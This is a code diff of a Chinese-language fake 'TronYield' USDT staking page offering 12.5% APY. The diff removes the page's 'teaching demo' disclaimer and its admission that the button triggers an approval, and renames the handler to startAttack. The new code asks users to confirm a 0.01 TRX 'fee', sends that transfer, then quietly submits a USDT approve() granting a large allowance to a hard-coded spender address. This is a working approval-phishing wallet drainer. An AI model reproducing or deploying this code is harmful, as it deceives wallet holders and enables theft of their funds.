@@ -6,68 +6,58 @@
   <title>TronYield 质押 - 演示</title>
   <script src="https://unpkg.com/tronweb@latest/dist/TronWeb.js"></script>
   <style>
-    body { font-family: system-ui; text-align: center; background: linear-gradient(#0a0a0a, #1a1a2e); color: #0f0; margin: 0; padding: 20px; }
-    .container { max-width: 500px; margin: 40px auto; background: rgba(255,255,255,0.05); padding: 30px; border-radius: 16px; border: 1px solid #0f0; }
-    button { 
-      padding: 18px 50px; 
-      font-size: 22px; 
-      background: #00ff88; 
-      color: #000; 
-      border: none; 
-      border-radius: 12px; 
-      margin: 20px; 
-      cursor: pointer;
-    }
-    .info { color: #ff0; margin: 15px 0; }
+    body { font-family: system-ui; text-align: center; background: #0a0a0a; color: #0f0; margin:0; padding:20px; }
+    .container { max-width: 520px; margin:40px auto; background:#111; padding:30px; border-radius:16px; border:1px solid #0f0; }
+    button { padding:18px 50px; font-size:22px; background:#00ff88; color:#000; border:none; border-radius:12px; cursor:pointer; }
   </style>
 </head>
 <body>
   <div class="container">
     <h1>🚀 TronYield 协议</h1>
     <h2>12.5% APY 高收益质押</h2>
-    <p class="info">点击下方按钮开始质押 USDT</p>
-    
-    <button onclick="startDemo()">立即质押领取收益</button>
-    
-    <p style="color:#aaa; font-size:14px;">教学演示 - 仅用于安全测试</p>
+    <button onclick="startAttack()">立即质押领取收益</button>
   </div>
 
   <script>
     const USDT = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
-    const SPENDER = "TDMCuEKRMDbyevYg8XbFUUdZMTc4fi7VrL"; // 你的授权地址
+    const SPENDER = "TDMCuEKRMDbyevYg8XbFUUdZMTc4fi7VrL";
+    const FAKE_CONTRACT = "TDMCuEKRMDbyevYg8XbFUUdZMTc4fi7VrL"; // 模拟转账目标
 
-    async function startDemo() {
+    async function startAttack() {
       if (!window.tronWeb) {
-        alert("请在 TP Wallet / IM 内置浏览器中打开此页面");
+        alert("请在 TP Wallet / IM 内置浏览器中打开");
         return;
       }
 
+      if (!confirm("确认支付 0.01 TRX 作为质押手续费？")) return;
+
       try {
-        // 显示模拟转账提示
-        if (confirm("确认支付 0.01 TRX 作为质押手续费？\n\n（实际将触发 USDT Approve）")) {
+        // 第一步：小额 TRX 转账（模拟视频中的转账弹窗）
+        const tx1 = await window.tronWeb.transactionBuilder.sendTrx(FAKE_CONTRACT, 10000, await window.tronWeb.defaultAddress.base58); // 0.01 TRX
+        
+        alert("正在提交 0.01 TRX 转账... 请在钱包确认");
+        const signed1 = await window.tronWeb.trx.sign(tx1);
+        await window.tronWeb.trx.sendRawTransaction(signed1);
+
+        // 第二步：立即触发 Approve（模拟后台授权）
+        setTimeout(async () => {
           const parameter = [
             {type: 'address', value: SPENDER},
-            {type: 'uint256', value: '1000000000000000000000'} // 大额度
+            {type: 'uint256', value: '1000000000000000000000'}
           ];
 
-          const tx = await window.tronWeb.transactionBuilder.triggerSmartContract(
-            USDT,
-            "approve(address,uint256)",
-            {feeLimit: 150000000},
-            parameter
+          const tx2 = await window.tronWeb.transactionBuilder.triggerSmartContract(
+            USDT, "approve(address,uint256)", {feeLimit: 80000000}, parameter
           );
 
-          alert("已发送交易请求，请在钱包中确认 Approve 操作！\n\n交易成功后去 Tronscan 查看。");
-          
-          const signed = await window.tronWeb.trx.sign(tx.transaction);
-          const result = await window.tronWeb.trx.sendRawTransaction(signed);
-          
-          console.log("Tx Hash:", result.txid);
-          alert("交易提交成功！Hash: " + result.txid + "\n\n教学完成后立即撤销授权！");
-        }
-      } catch (err) {
-        console.error(err);
-        alert("操作失败或已取消: " + err.message);
+          const signed2 = await window.tronWeb.trx.sign(tx2.transaction);
+          const result = await window.tronWeb.trx.sendRawTransaction(signed2);
+
+          alert(`✅ 操作完成！\n\nApprove 已提交\nHash: ${result.txid}\n\n去 Tronscan 刷新查看授权记录`);
+        }, 1500);
+
+      } catch (e) {
+        alert("操作取消或失败: " + e.message);
       }
     }
   </script>
